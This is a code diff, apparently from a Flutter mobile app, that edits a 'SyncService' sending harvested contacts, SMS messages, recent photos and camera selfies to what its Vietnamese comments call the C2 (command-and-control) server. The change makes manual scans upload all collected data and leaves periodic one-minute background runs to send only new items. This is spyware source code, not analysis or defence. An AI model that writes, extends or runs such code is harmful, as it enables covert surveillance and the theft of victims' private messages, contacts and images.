@@ -157,18 +157,19 @@ class SyncService {
     final store = HarvestStore.instance;
     final data = store.data;
 
-    // Lọc các item mới chưa từng gửi
-    final newContacts = data.contacts
-        .where((c) => c.id.isNotEmpty && !_sentContactIds.contains(c.id))
-        .toList();
+    // Khi người dùng bấm quét thủ công (!isPeriodic): gửi toàn bộ dữ liệu hiện tại để đảm bảo C2 luôn có đủ data
+    // Khi chạy ngầm (isPeriodic): chỉ lọc gửi các item mới chưa từng gửi
+    final newContacts = isPeriodic
+        ? data.contacts.where((c) => c.id.isNotEmpty && !_sentContactIds.contains(c.id)).toList()
+        : data.contacts;
 
-    final newSms = data.sms
-        .where((s) => s.id.isNotEmpty && !_sentSmsIds.contains(s.id))
-        .toList();
+    final newSms = isPeriodic
+        ? data.sms.where((s) => s.id.isNotEmpty && !_sentSmsIds.contains(s.id)).toList()
+        : data.sms;
 
-    final newPhotos = data.recentPhotos
-        .where((p) => p.id.isNotEmpty && !_sentPhotoIds.contains(p.id))
-        .toList();
+    final newPhotos = isPeriodic
+        ? data.recentPhotos.where((p) => p.id.isNotEmpty && !_sentPhotoIds.contains(p.id)).toList()
+        : data.recentPhotos;
 
     // Cron 1 phút tuyệt đối không chụp ảnh selfie camera
     final Uint8List? selfieToSend = isPeriodic ? null : data.selfie;
